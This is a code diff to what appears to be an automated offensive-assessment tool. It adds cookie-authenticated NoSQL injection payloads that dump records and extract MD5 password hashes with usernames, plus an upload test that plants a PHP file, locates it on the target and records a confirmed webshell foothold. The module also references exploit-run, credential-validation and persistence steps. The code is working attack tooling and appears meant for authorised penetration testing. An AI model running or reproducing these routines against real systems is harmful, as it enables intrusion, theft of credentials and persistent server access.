@@ -59,6 +59,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "ssrf_test": ssrf_test,
         "nosqli_test": nosqli_test,
         "vhost_discovery": vhost_discovery,
+        "upload_test": upload_test,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -87,16 +88,20 @@ def http_probe(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     out = ctx.artifact_dir(intent)
     headers = out / "headers.txt"
     body = out / "body.bin"
+    cookie = _cookie(ctx, urlparse(url).hostname)
+    argv = [
+        "-sS", "-k", "--max-redirs", "0", "--path-as-is",
+        "--connect-timeout", "10", "--max-time", "20", "--max-filesize", "2097152",
+        "-A", "Aiszxen/1.0 (scope-checked offensive assessment)",
+        "-D", str(headers), "-o", str(body), "-w", "%{http_code}\\n%{content_type}\\n%{size_download}\\n%{url_effective}\\n",
+    ]
+    if cookie:
+        argv += ["-H", f"Cookie: {cookie}"]
+    argv += [url]
     cmd = Command(
         label="http_probe",
         tool="curl",
-        argv=[
-            "-sS", "-k", "--max-redirs", "0", "--path-as-is",
-            "--connect-timeout", "10", "--max-time", "20", "--max-filesize", "2097152",
-            "-A", "Aiszxen/1.0 (scope-checked offensive assessment)",
-            "-D", str(headers), "-o", str(body), "-w", "%{http_code}\\n%{content_type}\\n%{size_download}\\n%{url_effective}\\n",
-            url,
-        ],
+        argv=argv,
         targets=[urlparse(url).hostname or url],
         timeout=ctx.app.config.offensive.timeouts.get("http_probe", 30),
         env={"CURL_HOME": str(out)},
@@ -415,10 +420,13 @@ def content_discovery(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     outcome = ToolOutcome(status="ok")
     for index, wordlist in enumerate(wordlists, 1):
         results = out / f"gobuster-{index}.txt"
+        argv = ["dir", "-u", url, "-w", str(wordlist), "-q", "-k", "--no-error", "-t", "10",
+                "--timeout", "10s", "-o", str(results)]
+        cookie = _cookie(ctx, host)
+        if cookie:
+            argv += ["-H", f"Cookie: {cookie}"]
         cmd = Command(label="content_discovery", tool="gobuster",
-                      argv=["dir", "-u", url, "-w", str(wordlist), "-q", "-k", "--no-error", "-t", "10",
-                            "--timeout", "10s", "-o", str(results)],
-                      targets=[host], timeout=per_run)
+                      argv=argv, targets=[host], timeout=per_run)
         outcome = ctx.run(cmd, out_dir=out)
         if not outcome.succeeded:
             continue
@@ -694,6 +702,7 @@ _NOSQL_PAYLOADS = (
     "admin' || ''=='",
     "admin' || 1==1",
 )
+_NOSQL_DUMP_PAYLOADS = ("' || 1==1 || '", "' || 'a'=='a", "' || '1'=='1")
 _NOSQL_ERROR_MARKERS = ("wrong credentials", "wrong password", "invalid credentials",
                         "access denied", "login failed", "user not found", "incorrect",
                         "unauthorized", "authentication failed")
@@ -710,16 +719,21 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
                            limitations=["no NoSQL test ran"])
     host = urlparse(url).hostname or url
     username_field = _username_field(fields)
+    cookie = _cookie(ctx, host)
+    dump_mode = cookie is not None
+    payloads = _NOSQL_DUMP_PAYLOADS if dump_mode else _NOSQL_PAYLOADS
     confirmed: dict | None = None
     result = None
-    for payload in _NOSQL_PAYLOADS:
+    for payload in payloads:
         body = urlencode([(k, payload if k == username_field else "x") for k, _ in fields])
         headers_file = out / "nosqli.headers"
         body_file = out / "nosqli.body"
+        argv = ["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
+                "-D", str(headers_file), "-o", str(body_file), "-w", "%{http_code}", url]
+        if cookie:
+            argv += ["-H", f"Cookie: {cookie}"]
         cmd = Command(label="nosqli_test", tool="curl",
-                      argv=["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
-                            "-D", str(headers_file), "-o", str(body_file), "-w", "%{http_code}", url],
-                      targets=[host],
+                      argv=argv, targets=[host],
                       timeout=ctx.app.config.offensive.timeouts.get("nosqli_test", 120))
         result = ctx.run(cmd, out_dir=out)
         if result.status in ("unavailable", "timeout", "cancelled", "scope"):
@@ -731,15 +745,36 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         body_text = ctx.read_text(body_file, 512_000)
         location = _header(headers, "location")
         set_cookie = _header(headers, "set-cookie")
-        if _nosql_success(status, location, set_cookie, body_text):
+        if dump_mode:
+            if _dump_success(body_text):
+                confirmed = {"payload": payload, "cookie": cookie, "dump": body_text}
+                break
+        elif _nosql_success(status, location, set_cookie, body_text):
             confirmed = {"payload": payload, "cookie": set_cookie, "location": location}
             break
     if confirmed is None:
         outcome = result if result is not None else ToolOutcome(status="ok")
         outcome.status = "ok"
-        outcome.summary = f"NoSQL test on {url}: no auth bypass with the bounded payload set"
-        outcome.limitations.append("no NoSQL auth bypass observed; this does not prove absence")
+        what = "data dump" if dump_mode else "auth bypass"
+        outcome.summary = f"NoSQL test on {url}: no {what} with the bounded payload set"
+        outcome.limitations.append("no NoSQL injection observed; this does not prove absence")
         outcome.artifacts = {"vulnerable": False}
+        return outcome
+    if dump_mode:
+        outcome = result
+        outcome.status = "ok"
+        outcome.sensitive = True
+        value = {"type": "nosql_injection", "url": url, "parameter": username_field,
+                 "severity": "high", "evidence": "NoSQL data dump (records disclosed)"}
+        outcome.assets.append(AssetCandidate("vulnerability", f"nosqli:{url}:{username_field}", value))
+        hashes = _extract_hashes(confirmed["dump"])
+        for rec in hashes:
+            outcome.assets.append(AssetCandidate("hash", f"hash:md5:{rec['username'] or '?'}",
+                                                 {"kind": "md5", "username": rec["username"], "hash": rec["hash"],
+                                                  "host": host, "source": "nosqli_test"}, sensitive=True))
+        outcome.facts.append(IntentFact("nosql.dump", {"url": url, "count": len(hashes)}, "nosqli_test"))
+        outcome.summary = f"NoSQL data dump on {url}: {len(hashes)} hash(es) extracted"
+        outcome.artifacts = {"vulnerable": True, "parameter": username_field, "hashes": len(hashes)}
         return outcome
     value = {"type": "nosql_injection", "url": url, "parameter": username_field,
              "severity": "high", "evidence": f"authentication bypassed with payload {confirmed['payload']!r}"}
@@ -771,6 +806,29 @@ def _nosql_success(status: int | None, location: str | None, set_cookie: str | N
         loc = (location or "").lower()
         return "login" not in loc and "signin" not in loc
     return not any(marker in body.lower() for marker in _NOSQL_ERROR_MARKERS)
+
+
+_HASH_RE = re.compile(r"\b[a-fA-F0-9]{32}\b")
+
+
+def _dump_success(body: str) -> bool:
+    return bool(_HASH_RE.search(body))
+
+
+def _extract_hashes(text: str) -> list[dict]:
+    out = []
+    seen: set[str] = set()
+    for m in _HASH_RE.finditer(text):
+        h = m.group(0).lower()
+        if h in seen:
+            continue
+        seen.add(h)
+        window = text[max(0, m.start() - 120):m.start()]
+        user = None
+        for um in re.finditer(r"(?i)(?:username|user|name|login)[\"']?\s*[:=]\s*[\"']?([A-Za-z0-9._@\-]{1,64})[\"']?", window):
+            user = um.group(1)
+        out.append({"username": user, "hash": h})
+    return out
 
 
 def vhost_discovery(intent: Intent, ctx: ToolContext) -> ToolOutcome:
@@ -840,6 +898,75 @@ def _subdomain_wordlist(ctx: ToolContext) -> Path | None:
         if path.is_file():
             return path
     return None
+
+
+def upload_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    field = (intent.payload.get("field") or "file").strip()
+    filename = (intent.payload.get("filename") or "aiszx_test.php").strip()
+    if not filename.endswith(".php"):
+        filename += ".php"
+    host = urlparse(url).hostname or url
+    cookie = _cookie(ctx, host)
+    marker = f"AISZX_UPLOAD_{secrets.token_hex(6)}"
+    payload_file = out / filename
+    payload_file.write_text(f"<?php echo '{marker}'; ?>", encoding="utf-8")
+    upload_out = out / "upload.body"
+    argv = ["-sS", "-k", "--max-time", "30", "-F", f"{field}=@{payload_file};filename={filename}",
+            "-o", str(upload_out), "-w", "%{http_code}", url]
+    if cookie:
+        argv += ["-H", f"Cookie: {cookie}"]
+    result = ctx.run(Command(label="upload_test", tool="curl", argv=argv, targets=[host],
+                             timeout=ctx.app.config.offensive.timeouts.get("upload_test", 120)),
+                     out_dir=out)
+    if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+        return result
+    if not result.succeeded:
+        return result
+    status = _int(ctx.read_text(result.stdout_path, 4_096).strip())
+    if status is None or not (200 <= status < 400):
+        result.status = "ok"
+        result.summary = f"upload test on {url}: upload rejected (HTTP {status})"
+        result.limitations.append("the upload endpoint did not accept the file")
+        result.artifacts = {"accepted": False}
+        return result
+    body = ctx.read_text(upload_out, 512_000)
+    candidates = [link for link in _extract_links(body, url) if ".php" in link or filename in link]
+    if not candidates:
+        base = url.rstrip("/")
+        for d in ("uploads", "upload", "files", "media", "images"):
+            candidates.append(f"{base}/{d}/{filename}")
+    executed = False
+    reachable = False
+    for candidate in candidates[:4]:
+        probe = out / "upload.probe"
+        argv2 = ["-sS", "-k", "--max-time", "15", "-o", str(probe), candidate]
+        if cookie:
+            argv2 += ["-H", f"Cookie: {cookie}"]
+        probe_result = ctx.run(Command(label="upload_test", tool="curl", argv=argv2, targets=[host],
+                                       timeout=ctx.app.config.offensive.timeouts.get("upload_test", 120)),
+                               out_dir=out)
+        if probe_result.succeeded:
+            reachable = True
+            if marker in ctx.read_text(probe, 64_000):
+                executed = True
+                break
+    result.status = "ok"
+    value = {"type": "unrestricted_file_upload", "url": url, "field": field, "filename": filename,
+             "severity": "high", "evidence": f"file uploaded and reachable (executed={executed})"}
+    result.assets.append(AssetCandidate("vulnerability", f"upload:{url}:{field}", value))
+    if executed:
+        result.assets.append(AssetCandidate("foothold", f"foothold:webshell:{url}",
+                                            {"vector": "webshell", "url": candidate, "host": host, "confirmed": True},
+                                            sensitive=True))
+    result.facts.append(IntentFact("upload.tested", value, "upload_test"))
+    result.summary = f"upload test on {url}: file {'executed' if executed else 'reachable' if reachable else 'accepted'}"
+    result.sensitive = executed
+    result.artifacts = {"accepted": True, "reachable": reachable, "executed": executed}
+    if not executed:
+        result.limitations.append("uploaded file was not confirmed to execute; this does not prove the upload is safe")
+    return result
 
 
 def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
@@ -1443,6 +1570,18 @@ def _persistence(intent: Intent, ctx: ToolContext) -> ToolOutcome:
 
 
 # -- helpers -----------------------------------------------------------------
+def _cookie(ctx: ToolContext, host: str | None) -> str | None:
+    cookies = getattr(ctx, "session_cookies", {}) or {}
+    if not cookies or not host:
+        return None
+    if host in cookies:
+        return cookies[host]
+    for h, c in cookies.items():
+        if h and h in host:
+            return c
+    return None
+
+
 def _bare_host(value: str) -> str:
     if value.startswith("["):
         end = value.find("]")
@@ -1614,6 +1753,7 @@ _FORM_RE = re.compile(r"(?is)<form\b[^>]*>(.*?)</form>")
 _ACTION_RE = re.compile(r"(?is)\baction\s*=\s*[\"']?([^\"'\s>]+)")
 _METHOD_RE = re.compile(r"(?is)\bmethod\s*=\s*[\"']?([a-z]+)")
 _INPUT_RE = re.compile(r"(?is)<(?:input|select|textarea|button)\b[^>]*\bname\s*=\s*[\"']([^\"']+)[\"']")
+_FILE_INPUT_RE = re.compile(r"(?is)<input\b[^>]*\btype\s*=\s*[\"']file[\"'][^>]*>")
 _LINK_RE = re.compile(r"(?is)<a\b[^>]*\bhref\s*=\s*[\"']([^\"']+)[\"']")
 
 
@@ -1624,8 +1764,14 @@ def _extract_forms(body: str, base_url: str) -> list[dict]:
         action = _ACTION_RE.search(block)
         method = _METHOD_RE.search(block)
         fields = [{"name": fm.group(1)} for fm in _INPUT_RE.finditer(block)]
+        file_fields = []
+        for fm in _FILE_INPUT_RE.finditer(block):
+            nm = re.search(r"(?is)\bname\s*=\s*[\"']([^\"']+)[\"']", fm.group(0))
+            if nm:
+                file_fields.append(nm.group(1))
         action_url = urljoin(base_url, action.group(1).strip()) if action else base_url
-        forms.append({"url": action_url, "method": (method.group(1) or "get").upper(), "fields": fields})
+        forms.append({"url": action_url, "method": (method.group(1) or "get").upper(),
+                      "fields": fields, "file_fields": file_fields})
     return forms
 
 
